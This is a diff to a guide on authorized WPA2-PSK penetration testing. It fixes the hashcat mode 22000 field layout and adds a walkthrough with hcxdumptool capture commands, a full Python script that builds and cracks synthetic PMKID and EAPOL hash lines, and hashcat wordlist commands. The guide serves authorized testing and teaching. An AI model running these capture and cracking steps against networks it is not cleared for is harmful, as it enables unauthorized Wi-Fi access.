@@ -353,7 +353,7 @@ everywhere it was reused, a human pattern needs a generator.
 | Analysis | Frame-level inspection, EAPOL dissection, MIC checks | Wireshark, tshark |
 
 ### hashcat concepts
-- WPA-PMKID-PBKDF2 mode (22000) is the current unified format
+- WPA-PBKDF2-PMKID+EAPOL mode (22000) is the current unified format
   covering both handshake (EAPOL) and PMKID hash lines. Older
   formats (2500 / 16800) appear in legacy evidence; convert
   deliberately and record the conversion.
@@ -666,7 +666,7 @@ network as resistant: the ordinary 4-way capture path remains
 fully available to anyone in range.
 
 ## Deep dive: the 22000 format and the conversion pipeline
-hashcat mode 22000 ("WPA-PMK-PMKID+EAPOL") is the current
+hashcat mode 22000 ("WPA-PBKDF2-PMKID+EAPOL") is the current
 unified text format. It replaced the binary hccapx format of
 mode 2500 and the PMKID-only text format of mode 16800; both
 legacy formats still appear in old evidence and in other tools'
@@ -678,22 +678,25 @@ Fields are `*`-separated. Two line types exist.
 
 PMKID line (type 01):
 
-    WPA*01*PMKID*AP_MAC*STA_MAC*ESSID_HEX***
+    WPA*01*PMKID*AP_MAC*STA_MAC*ESSID_HEX***MESSAGEPAIR
 
 - PMKID: 32 hex chars, the truncated HMAC from the PMKID
   section above.
 - ESSID_HEX: the SSID bytes hex-encoded, because SSIDs are
   arbitrary byte strings and not safely printable.
-- The three trailing fields (ANonce, EAPOL, message pair) are
-  empty; the trailing asterisks are part of the format.
+- The ANonce and EAPOL fields are empty (the trailing asterisks
+  are part of the format); MESSAGEPAIR still records where the
+  PMKID was taken from, for example `01` for a PMKID from the AP.
 
 EAPOL line (type 02):
 
-    WPA*02*MIC*KEYVER*AP_MAC*STA_MAC*ESSID_HEX*ANONCE*EAPOL_HEX*MESSAGEPAIR
+    WPA*02*MIC*AP_MAC*STA_MAC*ESSID_HEX*ANONCE*EAPOL_HEX*MESSAGEPAIR
 
-- MIC: the 16-byte MIC from message 2 (or 3), hex.
-- KEYVER: the Key Descriptor Version (1, 2, or 3) selecting the
-  MIC algorithm, per the table in the cryptography section.
+- MIC: the 16-byte MIC from message 2 (or 3), hex. There is no
+  separate key-version field: the Key Descriptor Version (1, 2,
+  or 3) selecting the MIC algorithm is read from the Key
+  Information field inside EAPOL_HEX, per the table in the
+  cryptography section.
 - ANONCE: the AP nonce from message 1 or 3, hex.
 - EAPOL_HEX: the complete EAPOL-Key frame of the MIC-bearing
   message, with its MIC field stored zeroed; the SNonce is read
@@ -1019,12 +1022,14 @@ def check_pmkid(fields, passphrase: bytes) -> bool:
 
 def check_eapol(fields, passphrase: bytes) -> bool:
     mic_want = bytes.fromhex(fields[2])
-    keyver = int(fields[3])
-    aa = bytes.fromhex(fields[4])
-    spa = bytes.fromhex(fields[5])
-    ssid = bytes.fromhex(fields[6])
-    anonce = bytes.fromhex(fields[7])
-    eapol = bytearray(bytes.fromhex(fields[8]))
+    aa = bytes.fromhex(fields[3])
+    spa = bytes.fromhex(fields[4])
+    ssid = bytes.fromhex(fields[5])
+    anonce = bytes.fromhex(fields[6])
+    eapol = bytearray(bytes.fromhex(fields[7]))
+    # Key Information is bytes 5-6 of the EAPOL-Key frame; its low
+    # three bits are the Key Descriptor Version.
+    keyver = int.from_bytes(eapol[5:7], "big") & 0x07
     # EAPOL-Key frame layout: the key nonce field starts at
     # byte 17 (4-byte 802.1X header + 13 fixed bytes) and the
     # MIC field occupies bytes 81..96. In message 2 the nonce
@@ -1330,6 +1335,204 @@ measured options with trade-offs, not as a generic checklist.
 - Treating PMKID absence as a configuration win without noting
   that ordinary handshake capture remains fully available.
 
+## Worked walkthrough
+
+End-to-end on a tester-owned lab AP (SSID `MUSE-LAB-24`, passphrase
+chosen by you, no other clients), then the same oracle chain proven
+offline with synthetic material so the pipeline can be validated on
+any machine, radio or not. Nothing here touches a network you do
+not own.
+
+> [!CAUTION]
+> **Authorization gate.** Record the lab AP's SSID, BSSID, channel,
+> and the permitted modes (passive, PMKID request, association)
+> before transmitting anything. On a real engagement those values
+> come from the scope record; the lab values below never transfer.
+
+### Step 1 — Capture from your own AP and convert
+
+With the lab AP powered and in range, and NetworkManager /
+wpa_supplicant stopped so they cannot fight the adapter for the
+interface (hcxdumptool puts the adapter into monitor mode itself;
+do not pre-set monitor mode with another tool):
+
+```bash
+sudo systemctl stop NetworkManager.service wpa_supplicant.service
+sudo hcxdumptool -i wlan0 -w lab-cap.pcapng --rds=1
+# Ctrl-C once the status display shows a PMKID or an EAPOL pair
+# for the lab BSSID, then restore normal networking:
+sudo systemctl start wpa_supplicant.service NetworkManager.service
+
+hcxpcapngtool -o lab.22000 -E lab-essids.txt lab-cap.pcapng
+sha256sum lab-cap.pcapng lab.22000
+grep -i "$(printf 'MUSE-LAB-24' | xxd -p -c 256)" lab.22000
+```
+
+Read the full `hcxpcapngtool` summary, not just the hash count:
+confirm the ESSID bytes decode to exactly `MUSE-LAB-24`, the BSSID
+is the lab AP's, and no replay-mismatch or zeroed-nonce warnings
+attach to the lines you keep. If the AP returns no PMKID, that is
+the documented absence case from the PMKID deep dive — reconnect
+the lab client and take the passive handshake instead; do not
+escalate to deauthentication unless the scope record allows it.
+
+### Step 2 — Prove the oracle offline, no radio required
+
+Save as `wpa_lab.py` and run `python3 wpa_lab.py`. It builds a
+PMKID line and an EAPOL message-2 line from invented lab values in
+the real mode-22000 layout, writes `lab.22000` and `lab-words.txt`,
+and cracks both lines against a five-candidate wordlist using only
+the standard library. This is the known-value pipeline check from
+Phase 6: if this does not recover the lab passphrase, no negative
+result on a real capture means anything.
+
+```python
+#!/usr/bin/env python3
+"""Offline WPA2-PSK lab: build PMKID + EAPOL oracles, crack both.
+
+Everything is synthetic and tester-owned: SSID, MACs, nonces and the
+passphrase are invented here. No radio is touched. The two hash lines
+written to lab.22000 use the real hashcat mode-22000 field layout, so
+the same file can be fed to `hashcat -m 22000` where hashcat exists.
+"""
+import hashlib
+import hmac
+import struct
+
+SSID = b"MUSE-LAB-24"
+AP = bytes.fromhex("00146c7e4080")
+STA = bytes.fromhex("000fb53a9c21")
+ANONCE = bytes(range(32))
+SNONCE = bytes(range(32, 64))
+PASSPHRASE = b"correct-horse-42"          # the lab AP's own PSK
+WORDLIST = [b"password123", b"letmein-2024", b"correct-horse-42",
+            b"Tr0ub4dor&3", b"muse-lab-24"]
+
+
+def pmk(passphrase, ssid):
+    return hashlib.pbkdf2_hmac("sha1", passphrase, ssid, 4096, 32)
+
+
+def prf(key, label, data, nbytes):
+    out, counter = b"", 0
+    while len(out) < nbytes:
+        out += hmac.new(key, label + b"\x00" + data + bytes([counter]),
+                        hashlib.sha1).digest()
+        counter += 1
+    return out[:nbytes]
+
+
+def kck(passphrase):
+    data = (min(AP, STA) + max(AP, STA)
+            + min(ANONCE, SNONCE) + max(ANONCE, SNONCE))
+    ptk = prf(pmk(passphrase, SSID), b"Pairwise key expansion", data, 48)
+    return ptk[:16]
+
+
+def build_eapol_m2(passphrase):
+    """A message-2 EAPOL-Key frame carrying a valid MIC (keyver 2)."""
+    rsn_ie = bytes.fromhex(
+        "30140100000fac040100000fac040100000fac020000")
+    frame = bytearray(99 + len(rsn_ie))
+    frame[0] = 2                                   # 802.1X version
+    frame[1] = 3                                   # type: Key
+    struct.pack_into(">H", frame, 2, len(frame) - 4)
+    frame[4] = 2                                   # descriptor: RSN
+    struct.pack_into(">H", frame, 5, 0x010A)       # key info, ver 2 + MIC
+    struct.pack_into(">H", frame, 7, 16)           # key length
+    struct.pack_into(">Q", frame, 9, 1)            # replay counter
+    frame[17:49] = SNONCE
+    struct.pack_into(">H", frame, 97, len(rsn_ie))  # key data length
+    frame[99:] = rsn_ie
+    mic = hmac.new(kck(passphrase), bytes(frame), hashlib.sha1).digest()[:16]
+    frame[81:97] = mic
+    return bytes(frame), mic
+
+
+def pmkid(passphrase):
+    return hmac.new(pmk(passphrase, SSID), b"PMK Name" + AP + STA,
+                    hashlib.sha1).digest()[:16]
+
+
+def hash_lines():
+    essid = SSID.hex()
+    eapol, mic = build_eapol_m2(PASSPHRASE)
+    zeroed = bytearray(eapol)
+    zeroed[81:97] = b"\x00" * 16                   # MIC stored zeroed
+    return [
+        f"WPA*01*{pmkid(PASSPHRASE).hex()}*{AP.hex()}*{STA.hex()}"
+        f"*{essid}***01",
+        f"WPA*02*{mic.hex()}*{AP.hex()}*{STA.hex()}*{essid}"
+        f"*{ANONCE.hex()}*{bytes(zeroed).hex()}*00",
+    ]
+
+
+def check(line, candidate):
+    f = line.split("*")
+    if f[1] == "01":
+        return hmac.compare_digest(pmkid(candidate), bytes.fromhex(f[2]))
+    frame = bytearray(bytes.fromhex(f[7]))
+    frame[81:97] = b"\x00" * 16
+    mic = hmac.new(kck(candidate), bytes(frame), hashlib.sha1).digest()[:16]
+    return hmac.compare_digest(mic, bytes.fromhex(f[2]))
+
+
+def main():
+    # Published IEEE 802.11i PMK vector guards the derivation itself.
+    assert pmk(b"password", b"IEEE").hex() == (
+        "f42c6fc52df0ebef9ebb4b90b38a5f90"
+        "2e83fe1b135a70e23aed762e9710a12e")
+    lines = hash_lines()
+    with open("lab.22000", "w", encoding="ascii") as fh:
+        fh.write("\n".join(lines) + "\n")
+    with open("lab-words.txt", "wb") as fh:
+        fh.write(b"\n".join(WORDLIST) + b"\n")
+    for line in lines:
+        hits = [w for w in WORDLIST if check(line, w)]
+        print(f"WPA*{line.split('*')[1]} oracle -> "
+              f"{[h.decode() for h in hits]}")
+        assert hits == [PASSPHRASE], hits
+    print("PROVEN: PMKID and EAPOL oracles both recover the lab PSK")
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
+```
+
+Expected output, exactly:
+
+```text
+WPA*01 oracle -> ['correct-horse-42']
+WPA*02 oracle -> ['correct-horse-42']
+PROVEN: PMKID and EAPOL oracles both recover the lab PSK
+```
+
+Where hashcat is installed, the generated file is the same input
+the real capture produces, so the GPU path is exercised unchanged:
+
+```bash
+hashcat -m 22000 lab.22000 lab-words.txt --potfile-path lab.potfile
+hashcat -m 22000 lab.22000 --potfile-path lab.potfile --show
+```
+
+### Step 3 — Interpret, report, clean up
+
+| Observation | Meaning | Next action |
+|---|---|---|
+| PMKID line present, passphrase recovered | Clientless oracle; anyone in range gets the same line | Report recovery cost (candidates, rate, time); rotate to a generated passphrase |
+| Only EAPOL line, passphrase recovered | Handshake oracle; needs a connecting client, still passive | Same report; note capture trigger and dwell time |
+| Lines present, wordlist exhausted | Not recovered within that budget — never "secure" | State candidates/strategies/time exactly; widen only within scope |
+| No PMKID, no handshake | Capture problem or quiet network, not resistance | Recapture passively; check channel lock and BSSID filter |
+
+Verify any recovered passphrase independently (the verification
+script in this skill, or one authorized association), store it
+only in the credential evidence location, and delete working
+captures, `lab.22000`, and the potfile per the retention agreement.
+Retest after rotation: the old passphrase must fail against a fresh
+capture, and the new generated passphrase must survive the same
+wordlist and rule budget that recovered the old one.
+
 ## Self-check
 Before closing the engagement, confirm each item in writing:
 
@@ -1363,23 +1566,27 @@ Before closing the engagement, confirm each item in writing:
   wpa_supplicant source tree test material.
 - Moriarty, K., Kaliski, B., Rusch, A., "PKCS #5: Password-
   Based Cryptography Specification Version 2.1", RFC 8018
-  (PBKDF2 definition). Housley, R., "Using Advanced Encryption
+  (PBKDF2 definition). http://www.rfc-editor.org/info/rfc8018 Housley, R., "Using Advanced Encryption
   Standard (AES) Key Wrap with Padding", and the AES Key Wrap
   specification, RFC 3394 (message 3 Key Data encryption).
 - Steube, J. (hashcat team), "New attack on WPA/WPA2 using
   PMKID", hashcat forum announcement and hashcat.net write-up,
   August 2018 - the original PMKID attack publication,
   including the HMAC-SHA1-128 derivation and the clientless
-  collection property.
-- hashcat documentation and wiki (hashcat.net): mode 22000
-  "WPA-PMK-PMKID+EAPOL" hash format specification, legacy
-  modes 2500 (hccapx) and 16800 (PMKID), attack modes, rule
-  engine, session/potfile handling, and the cap2hashcat
-  conversion tooling.
-- ZerBea, hcxtools and hcxdumptool documentation (GitHub
-  project pages): hcxdumptool capture and PMKID solicitation
-  flags, hcxpcapngtool conversion outputs, session summary
-  fields, and message-pair semantics for 22000 lines.
+  collection property. https://hashcat.net/forum/thread-7717.html
+- hashcat documentation and wiki: mode 22000
+  "WPA-PBKDF2-PMKID+EAPOL" hash format specification (field
+  layout and message-pair bitmask), legacy modes 2500 (hccapx)
+  and 16800 (PMKID), capture/conversion workflow, and the
+  cap2hashcat conversion tooling.
+  https://hashcat.net/wiki/doku.php?id=cracking_wpawpa2
+  https://hashcat.net/cap2hashcat/
+- ZerBea, hcxtools and hcxdumptool documentation: hcxdumptool
+  capture and PMKID solicitation flags, hcxpcapngtool conversion
+  outputs, session summary fields, and message-pair semantics
+  for 22000 lines.
+  https://github.com/ZerBea/hcxdumptool
+  https://github.com/ZerBea/hcxtools
 - Aircrack-ng project documentation (aircrack-ng.org):
   airodump-ng capture, aireplay-ng deauthentication behaviour,
   aircrack-ng and airolib-ng cracking, and the bundled
